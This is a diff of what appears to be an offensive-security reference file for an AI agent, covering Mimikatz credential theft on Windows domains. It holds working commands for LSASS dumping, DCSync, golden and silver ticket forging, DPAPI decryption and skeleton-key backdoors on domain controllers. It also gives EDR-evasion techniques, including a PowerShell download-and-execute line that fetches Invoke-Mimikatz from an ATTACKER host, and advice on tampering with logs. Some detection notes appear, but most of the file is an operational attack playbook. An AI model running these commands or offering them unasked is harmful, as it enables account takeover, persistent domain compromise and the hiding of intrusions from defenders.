@@ -12,7 +12,8 @@ metadata:
 
 > Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.
 
-Windows credential extraction — LSASS dump, DPAPI, Kerberos, token impersonation, and ticket attacks.
+Windows credential extraction — LSASS dump, DPAPI, Kerberos, token
+impersonation, and ticket attacks.
 
 ## Privilege Requirement
 
@@ -30,7 +31,8 @@ Run from admin shell. If UAC active: run mimikatz.exe as Administrator.
 
 ### sekurlsa::logonpasswords
 
-Dump all cached credentials from LSASS — NTLM hashes, plaintext (if WDigest enabled), Kerberos keys.
+Dump all cached credentials from LSASS — NTLM hashes, plaintext (if WDigest
+enabled), Kerberos keys.
 
 ```
 privilege::debug
@@ -88,7 +90,9 @@ sekurlsa::kerberos
 
 ### sekurlsa::ekeys
 
-Dump Kerberos encryption keys only (AES128 / AES256 / DES / RC4) — tighter output than `logonpasswords` when you just need keys for `kerberos::golden /aes256:` or offline cracking.
+Dump Kerberos encryption keys only (AES128 / AES256 / DES / RC4) — tighter
+output than `logonpasswords` when you just need keys for `kerberos::golden
+/aes256:` or offline cracking.
 
 ```
 sekurlsa::ekeys
@@ -110,7 +114,8 @@ lsadump::sam
 
 ### lsadump::secrets
 
-Dump LSA secrets (service account passwords, DPAPI master keys, machine account hash, cached domain credentials).
+Dump LSA secrets (service account passwords, DPAPI master keys, machine account
+hash, cached domain credentials).
 
 ```
 token::elevate
@@ -137,7 +142,8 @@ Crack: `hashcat -a 0 -m 2100 cache_hashes.txt wordlist.txt`
 
 ### lsadump::dcsync
 
-DCSync — pull any account's hash from DC using replication API. Requires DA or explicit replication rights.
+DCSync — pull any account's hash from DC using replication API. Requires DA or
+explicit replication rights.
 
 ```
 # Single account
@@ -161,13 +167,22 @@ lsadump::lsa /inject
 lsadump::lsa /inject /name:krbtgt_8245   # RODC krbtgt — extracts AES256 key needed for RODC golden ticket
 ```
 
-**RODC krbtgt extraction**: `lsadump::lsa /inject /name:krbtgt_XXXXX` as SYSTEM on the RODC is the **only reliable method** to get the AES256 key — it never appears in an offline `ntds.dit` dump. Output contains `aes256_hmac (4096) : <hex>` under `Kerberos-Newer-Keys`, the key needed for `Rubeus.exe golden /rodcNumber:XXXXX /aes256:<key>` or `ticketer.py -aesKey <key>`. Full RODC workflow (kvno encoding, PRP, forge/reveal commands): `active-directory-technique/references/rodc-attacks.md`.
+**RODC krbtgt extraction**: `lsadump::lsa /inject /name:krbtgt_XXXXX` as SYSTEM
+on the RODC is the **only reliable method** to get the AES256 key — it never
+appears in an offline `ntds.dit` dump. Output contains `aes256_hmac (4096) :
+<hex>` under `Kerberos-Newer-Keys`, the key needed for `Rubeus.exe golden
+/rodcNumber:XXXXX /aes256:<key>` or `ticketer.py -aesKey <key>`. Full RODC
+workflow (kvno encoding, PRP, forge/reveal commands):
+`active-directory-technique/references/rodc-attacks.md`.
 
 ### Headless execution (no console)
 
-When running mimikatz via SCM-based remote execution (smbexec, service creation, scheduled tasks), there is no console attached and stdout/stderr are not captured by the calling tool.
+When running mimikatz via SCM-based remote execution (smbexec, service creation,
+scheduled tasks), there is no console attached and stdout/stderr are not
+captured by the calling tool.
 
-**Solution**: use mimikatz's built-in `log` command to write output to a file on the target, then retrieve the file via SMB.
+**Solution**: use mimikatz's built-in `log` command to write output to a file on
+the target, then retrieve the file via SMB.
 
 ```
 # Run via service/smbexec — output to file
@@ -177,7 +192,8 @@ mimikatz.exe "privilege::debug" "log C:\Windows\Temp\mk.txt" "lsadump::lsa /inje
 smbclient.py -k -no-pass //TARGET/ADMIN$ -c "get Temp\mk.txt"
 ```
 
-Do NOT use shell redirect (`> file.txt 2>&1`) for mimikatz via SCM — it produces empty files because the service process has no console handles.
+Do NOT use shell redirect (`> file.txt 2>&1`) for mimikatz via SCM — it produces
+empty files because the service process has no console handles.
 
 ---
 
@@ -225,7 +241,8 @@ kerberos::purge
 
 ## 4. Golden Ticket
 
-Forge TGT using krbtgt hash — persists even after password resets (until krbtgt is reset twice).
+Forge TGT using krbtgt hash — persists even after password resets (until krbtgt
+is reset twice).
 
 **Requirements:** krbtgt NTLM hash, domain SID, domain name, target username.
 
@@ -255,7 +272,8 @@ kerberos::golden /user:administrator /domain:corp.local /sid:S-1-5-21-... /krbtg
 
 ## 5. Silver Ticket
 
-Forge TGS for specific service using service account hash — does not touch DC (no DC logs).
+Forge TGS for specific service using service account hash — does not touch DC
+(no DC logs).
 
 **Requirements:** service account NTLM hash, domain SID, SPN, target username.
 
@@ -293,7 +311,8 @@ sekurlsa::pth /user:administrator /domain:corp.local /ntlm:HASH /run:"mmc.exe"
 
 ## 7. Token Manipulation
 
-Impersonate tokens from other processes — escalate or pivot without credential extraction.
+Impersonate tokens from other processes — escalate or pivot without credential
+extraction.
 
 ```
 # List available tokens
@@ -326,7 +345,8 @@ token::revert
 
 ## 8. DPAPI — Decrypting Secrets
 
-DPAPI protects browser credentials, vault passwords, wifi keys, RDP credentials, and more.
+DPAPI protects browser credentials, vault passwords, wifi keys, RDP credentials,
+and more.
 
 ### Browser credentials (Chrome, Edge)
 
@@ -443,7 +463,9 @@ sekurlsa::logonpasswords
 
 ### CLI / IOA evasion patterns (observed in the wild)
 
-Signature detections that key on the `mimikatz.exe` filename or the literal `sekurlsa::logonpasswords` string are trivially bypassed. Patterns seen by CrowdStrike OverWatch:
+Signature detections that key on the `mimikatz.exe` filename or the literal
+`sekurlsa::logonpasswords` string are trivially bypassed. Patterns seen by
+CrowdStrike OverWatch:
 
 **1. Rename the binary + stage under trusted path**
 
@@ -452,7 +474,9 @@ copy mimikatz.exe C:\ProgramData\p.exe
 C:\ProgramData\p.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
 ```
 
-Staging paths seen in the wild: `C:\ProgramData\p.exe`, `C:\Windows\Security\mnl.exe`. Combine with `log outfile.txt` when running via SCM/WMI (no console attached).
+Staging paths seen in the wild: `C:\ProgramData\p.exe`,
+`C:\Windows\Security\mnl.exe`. Combine with `log outfile.txt` when running via
+SCM/WMI (no console attached).
 
 **2. Batch-file lifecycle (copy → run → collect → cleanup)**
 
@@ -470,7 +494,8 @@ del /f C:\Windows\Temp\p.exe C:\Windows\Temp\o.txt
 powershell -ep Bypass -NoP -NonI -NoLogo -c "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER/Invoke-Mimikatz.ps1'); Invoke-Mimikatz -Command 'privilege::debug` sekurlsa`::`logonpasswords `exit'"
 ```
 
-Backticks split `sekurlsa::logonpasswords` at the string-scan layer; PowerShell reassembles it before execution. Same works with `'s'+'ekurlsa'` concatenation.
+Backticks split `sekurlsa::logonpasswords` at the string-scan layer; PowerShell
+reassembles it before execution. Same works with `'s'+'ekurlsa'` concatenation.
 
 **4. WMIC remote push (fan out to many hosts)**
 
@@ -482,28 +507,44 @@ wmic /NODE:"TARGET" /USER:"DOMAIN\admin" /PASSWORD:"pw" process call create ^
 for /F %h in (hosts.txt) do wmic /NODE:%h /USER:... process call create "cmd.exe /c ..."
 ```
 
-`wmic` is deprecated on Win11 24H2+ — use `Invoke-CimMethod -ClassName Win32_Process -MethodName Create` on modern targets.
+`wmic` is deprecated on Win11 24H2+ — use `Invoke-CimMethod -ClassName
+Win32_Process -MethodName Create` on modern targets.
 
 **5. Custom forks with renamed modules/commands**
-Attacker-modified builds have been observed replacing the command table so calls look like `mnl.exe pr::dg sl::lp et` instead of `mimikatz.exe privilege::debug sekurlsa::logonpasswords exit`. Stock mimikatz does **not** accept these abbreviations — only recompiled forks. String-based cmdline detections fail; pivot detection to LSASS handle-access IOAs.
+Attacker-modified builds have been observed replacing the command table so calls
+look like `mnl.exe pr::dg sl::lp et` instead of `mimikatz.exe privilege::debug
+sekurlsa::logonpasswords exit`. Stock mimikatz does **not** accept these
+abbreviations — only recompiled forks. String-based cmdline detections fail;
+pivot detection to LSASS handle-access IOAs.
 
-**Detection-flip takeaway**: chain multiple weak signals (LSASS handle access + unusual parent process + `.kirbi`/`log` artifact + short-lived child of `wmiprvse.exe`/`services.exe`) rather than any single filename or cmdline substring.
+**Detection-flip takeaway**: chain multiple weak signals (LSASS handle access +
+unusual parent process + `.kirbi`/`log` artifact + short-lived child of
+`wmiprvse.exe`/`services.exe`) rather than any single filename or cmdline
+substring.
 
 ### Beacon / BOF command prefixes
 
-When invoked via Cobalt Strike Beacon's `mimikatz` command (or compatible BOF loaders), two prefixes change execution context:
+When invoked via Cobalt Strike Beacon's `mimikatz` command (or compatible BOF
+loaders), two prefixes change execution context:
 
-- `!command` — elevate to SYSTEM before running (equivalent to `token::elevate` + command). Example: `mimikatz !sekurlsa::logonpasswords`.
-- `@command` — keep Beacon's current access token (do NOT drop back to Beacon's process token). Useful with `make_token`/`steal_token`. Example: `mimikatz @lsadump::dcsync /user:krbtgt`.
-- Chain multiple commands with `;` (max 511 chars): `mimikatz crypto::capi ; crypto::certificates /systemstore:local_machine /store:my /export`.
+- `!command` — elevate to SYSTEM before running (equivalent to `token::elevate`
+  + command). Example: `mimikatz !sekurlsa::logonpasswords`.
+- `@command` — keep Beacon's current access token (do NOT drop back to Beacon's
+  process token). Useful with `make_token`/`steal_token`. Example: `mimikatz
+  @lsadump::dcsync /user:krbtgt`.
+- Chain multiple commands with `;` (max 511 chars): `mimikatz crypto::capi ;
+  crypto::certificates /systemstore:local_machine /store:my /export`.
 
 ---
 
 ## Skeleton Key — Domain Persistence
 
-`misc::skeleton` patches LSASS on a Domain Controller so a single master password (default: `mimikatz`) authenticates **any** domain account, while real passwords keep working. Memory-only — gone on DC reboot.
+`misc::skeleton` patches LSASS on a Domain Controller so a single master
+password (default: `mimikatz`) authenticates **any** domain account, while real
+passwords keep working. Memory-only — gone on DC reboot.
 
-**Requirements**: DA (or equivalent local admin on the DC), SeDebugPrivilege, code execution on the DC itself.
+**Requirements**: DA (or equivalent local admin on the DC), SeDebugPrivilege,
+code execution on the DC itself.
 
 ```
 # On the DC, as SYSTEM/DA
@@ -522,9 +563,12 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
 
 **Operational notes**:
 
-- **Push to every DC in the site.** Skeleton key does not replicate; users hitting an unpatched DC authenticate normally and the backdoor won't trigger.
-- **Server 2019 confirmed working. Server 2022 and later may fail** if AES-only Kerberos is enforced (skeleton downgrades to RC4).
-- **PPL bypass first** if LSASS runs as PPL (Win10/Server 2016+ with `RunAsPPL=1`):
+- **Push to every DC in the site.** Skeleton key does not replicate; users
+  hitting an unpatched DC authenticate normally and the backdoor won't trigger.
+- **Server 2019 confirmed working. Server 2022 and later may fail** if AES-only
+  Kerberos is enforced (skeleton downgrades to RC4).
+- **PPL bypass first** if LSASS runs as PPL (Win10/Server 2016+ with
+  `RunAsPPL=1`):
 
   ```
   privilege::debug
@@ -534,12 +578,14 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
   !-                                        # unload driver
   ```
 
-- **Custom master password** is not supported by stock `misc::skeleton` — the default `mimikatz` string is hardcoded. Forks exist that change it.
+- **Custom master password** is not supported by stock `misc::skeleton` — the
+  default `mimikatz` string is hardcoded. Forks exist that change it.
 
 **Detection vectors**:
 
 - Kerberos Event 4769 with RC4 encryption for accounts normally using AES.
-- Kernel driver install (`mimidrv.sys`) — Event 7045 with service name matching `mimidrv`:
+- Kernel driver install (`mimidrv.sys`) — Event 7045 with service name matching
+  `mimidrv`:
 
   ```powershell
   Get-WinEvent -FilterHashtable @{Logname='System';ID=7045} | ?{$_.Message -like '*mimidrv*'}
@@ -547,7 +593,8 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
 
 - LSASS memory tampering signatures (EDR-specific).
 
-**Cleanup**: reboot the DC. There is no in-mimikatz "unpatch" command; the patch is memory-only.
+**Cleanup**: reboot the DC. There is no in-mimikatz "unpatch" command; the patch
+is memory-only.
 
 ---
 
@@ -596,14 +643,23 @@ exit
 
 ## OPSEC Notes
 
-- `sekurlsa::logonpasswords` opens a handle to LSASS (access rights `0x1010`) → triggers EDR alerts
-- `lsadump::dcsync` generates Event 4662 (replication requested) on DC — monitored
-- Dropping `mimikatz.exe` binary → high-confidence EDR/AV detection (use in-memory or BOF)
-- Use `comsvcs.dll MiniDump` for LSASS dump — it's a LOLBin, less detected than procdump
-- AES256 keys for Golden/Silver Tickets avoid RC4 downgrade alert (Event 4769 with RC4 flag)
-- Token elevation (`token::elevate`) is needed before `lsadump::sam/secrets` — do it before
+- `sekurlsa::logonpasswords` opens a handle to LSASS (access rights `0x1010`) →
+  triggers EDR alerts
+- `lsadump::dcsync` generates Event 4662 (replication requested) on DC —
+  monitored
+- Dropping `mimikatz.exe` binary → high-confidence EDR/AV detection (use
+  in-memory or BOF)
+- Use `comsvcs.dll MiniDump` for LSASS dump — it's a LOLBin, less detected than
+  procdump
+- AES256 keys for Golden/Silver Tickets avoid RC4 downgrade alert (Event 4769
+  with RC4 flag)
+- Token elevation (`token::elevate`) is needed before `lsadump::sam/secrets` —
+  do it before
 - Log `exit` at end to capture mimikatz output when redirecting stdout
-- `event::clear` wipes Security/System/Application evtx from inside mimikatz (needs SYSTEM). Loud on its own — generates Event 1102 (audit log cleared) which most SOCs alert on. Prefer `wevtutil cl` on specific logs, or selective log-record tampering, over `event::clear`.
+- `event::clear` wipes Security/System/Application evtx from inside mimikatz
+  (needs SYSTEM). Loud on its own — generates Event 1102 (audit log cleared)
+  which most SOCs alert on. Prefer `wevtutil cl` on specific logs, or selective
+  log-record tampering, over `event::clear`.
 
 ## Resources
 
